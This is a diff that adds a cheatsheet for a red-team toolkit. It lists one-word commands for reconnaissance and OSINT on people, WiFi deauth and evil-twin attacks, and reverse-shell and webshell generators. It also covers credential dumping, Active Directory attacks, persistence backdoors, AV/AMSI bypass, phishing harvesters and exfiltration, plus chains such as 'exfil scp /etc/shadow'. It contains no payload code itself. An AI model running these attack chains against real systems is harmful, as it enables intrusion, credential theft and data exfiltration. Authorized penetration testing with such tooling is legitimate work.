@@ -1,0 +1,168 @@
+╔══════════════════════════════════════════════════════════════╗
+║           DICK TRACY RED TEAM TOOLKIT — CHEATSHEET          ║
+║              One word. One command. Full attack.             ║
+╚══════════════════════════════════════════════════════════════╝
+
+═══════════════════ RECONNAISSANCE ═══════════════════
+
+  recon <target>              Full target recon (ping, ports, services, OS)
+  osint person <name>         Person lookup (Sherlock, social media)
+  osint domain <domain>       Domain intel (DNS, WHOIS, subdomains, emails)
+  osint email <email>         Email breach check, linked accounts
+  osint username <user>       Username search across platforms
+  osint company <name>        Company recon (employees, tech stack, dorks)
+  osint ip <ip>               IP geolocation, WHOIS, reverse DNS
+  netmap <subnet>             Network discovery (ARP, port sweep, services)
+
+═══════════════════ WIFI ATTACKS ═══════════════════
+
+  wificap <interface>         WiFi capture → crack pipeline
+  pineapple connect           SSH to WiFi Pineapple
+  pineapple status            System/interface/client status
+  pineapple scan [secs]       Scan nearby networks
+  pineapple capture <BSSID> <ch>  Capture handshakes
+  pineapple deauth <BSSID> [n]    Deauth attack
+  pineapple evil-twin <SSID>      Deploy evil twin AP
+  pineapple pull              Pull all loot from Pineapple
+  lurk                        Passive WiFi recon (hcxdumptool)
+
+  Env: PINEAPPLE_IP (default 172.16.42.1)
+
+═══════════════════ WEB ATTACKS ═══════════════════
+
+  webaudit <url>              Web security audit (headers, SSL, dirs, nikto)
+  enum <target>               Auto-detect & enumerate services
+  vuln <target>               Vulnerability scanner (nmap scripts, CVE)
+
+═══════════════════ EXPLOITATION ═══════════════════
+
+  payload bash <ip> <port>        Bash reverse shell + encoded variants
+  payload python <ip> <port>      Python reverse shell
+  payload php <ip> <port>         PHP reverse shell + webshell
+  payload nc <ip> <port>          Netcat reverse shells
+  payload powershell <ip> <port>  PowerShell reverse shell
+  payload msfvenom <ip> <port>    Multi-platform msfvenom payloads
+  payload webshell                Write webshells to disk
+
+  listener <port> [type]      Start listener (nc/ncat/socat/msf/http)
+  lateral psexec <target> [user:pass]   PsExec shell
+  lateral wmi <target> [user:pass]      WMI exec
+  lateral winrm <target> [user:pass]    Evil-WinRM
+  lateral ssh <target> [user:pass]      SSH connect/brute
+  lateral cme <target> [user:pass]      CrackMapExec spray
+  lateral pth <target>                  Pass-the-Hash reference
+
+═══════════════════ CREDENTIALS ═══════════════════
+
+  creds dump                  Credential dump techniques (Linux/Windows)
+  creds crack <hashfile>      Hash cracking with hashcat/john
+  creds spray <target>        Password spraying (SMB/SSH/HTTP/Kerberos)
+  creds responder [run]       LLMNR/NBT-NS poisoning
+  creds mimikatz              Mimikatz command reference
+  creds ntds <DC>             NTDS.dit extraction
+  creds secrets [path]        Secret hunting (git, env, config files)
+
+═══════════════════ ACTIVE DIRECTORY ═══════════════════
+
+  ad enum <target> [user:pass]        AD enumeration (enum4linux, LDAP)
+  ad kerberoast <DC> [domain/u:p]     Kerberoast attack
+  ad asrep <DC> [domain/u:p]          AS-REP roasting
+  ad bloodhound <domain> [u:p]        BloodHound collection
+  ad dcsync <DC> [domain/u:p]         DCSync hash dump
+  ad zerologon <DC>                   Zerologon CVE check
+
+═══════════════════ POST-EXPLOITATION ═══════════════════
+
+  privesc                     Local privilege escalation enum
+  persist cron [port]         Crontab reverse shell persistence
+  persist ssh-key             SSH key implant
+  persist service             Systemd service backdoor
+  persist bashrc              Shell RC file backdoor
+  persist suid                SUID binary persistence
+  persist webshell            Webshell persistence
+  persist check               Detect persistence on current system
+
+═══════════════════ PIVOTING & TUNNELING ═══════════════════
+
+  pivot ssh <target> [port]           SSH SOCKS proxy
+  pivot sshforward <target> <lp> <rp> SSH local port forward
+  pivot chisel                        Chisel reverse tunnel
+  pivot ligolo                        Ligolo-ng setup
+  pivot socat <target> <lp> <rp>      Socat port relay
+
+═══════════════════ EXFILTRATION ═══════════════════
+
+  exfil http <file>           HTTP upload exfil
+  exfil nc <file>             Netcat exfil
+  exfil dns <file>            DNS tunnel exfil (stealthy)
+  exfil smb <file>            SMB share exfil
+  exfil scp <file> [dest]     SCP/rsync exfil
+  exfil base64 <file>         Base64 encode for copy/paste
+  exfil steg <file>           Steganography techniques
+
+═══════════════════ EVASION & BYPASS ═══════════════════
+
+  evasion obfuscate <file>    Payload obfuscation
+  evasion encode <string>     Multi-format encoding (b64, url, hex, unicode)
+  evasion amsi                AMSI bypass techniques
+  evasion firewall            Network/firewall bypass
+  evasion av-check            Detect AV/EDR on target
+  evasion proxy               Proxy chain setup
+
+═══════════════════ SOCIAL ENGINEERING ═══════════════════
+
+  soceng phish                Phishing setup (GoPhish, SMTP)
+  soceng clone <url>          Clone website
+  soceng harvest              Credential harvester (PHP/Python)
+  soceng qr <url>             Malicious QR code generator
+  soceng usb                  USB/Rubber Ducky attacks
+  soceng pretext              Social engineering scripts/pretexts
+
+═══════════════════ FLIPPER ZERO / RF HACKING ═══════════════════
+
+  flipper connect             Connect to Flipper Zero via USB
+  flipper subghz <action>     Sub-GHz radio attacks (scan/capture/replay)
+  flipper nfc <action>        NFC read/write/emulate
+  flipper rfid <action>       RFID clone/emulate
+  flipper ir <action>         IR capture/replay
+  flipper badusb <payload>    Deploy BadUSB scripts
+  flipper gpio <action>       GPIO interface tools
+
+═══════════════════ AI & UTILITIES ═══════════════════
+
+  ai "<question>"             Smart AI router (local → free APIs)
+  content <type>              Content generator (tweet/tip/blog/email)
+  dt <command>                Dick Tracy master toolkit
+  cheat                       Show this cheatsheet
+
+═══════════════════ COMMON WORKFLOWS ═══════════════════
+
+  # Full external pentest:
+  osint domain target.com → recon target.com → webaudit https://target.com → vuln target.com
+
+  # WiFi attack chain:
+  lurk → wificap wlan1 → creds crack hashes.hc22000
+
+  # Pineapple remote attack:
+  pineapple connect → pineapple scan → pineapple capture BSSID CH → pineapple pull → creds crack
+
+  # Internal network:
+  netmap 10.10.10.0/24 → enum 10.10.10.5 → lateral cme 10.10.10.0/24 user:pass
+
+  # AD attack chain:
+  ad enum DC → ad kerberoast DC domain/user:pass → creds crack hashes → lateral pth target
+
+  # Post-exploitation:
+  privesc → persist cron → pivot ssh target → exfil scp /etc/shadow
+
+  # Credential harvest:
+  soceng clone https://target.com/login → soceng harvest → listener 8080
+
+  # Flipper Zero + WiFi:
+  flipper subghz scan → flipper nfc read → pineapple scan
+
+═══════════════════════════════════════════════════════════════
+  All loot saves to: ~/.openclaw/workspace/dicktracy/loot/
+  Wordlists: /mnt/external/laptop-offload/wordlists/
+  Hashcat rules: /mnt/external/laptop-offload/wordlists/hashcat-rules/
+═══════════════════════════════════════════════════════════════
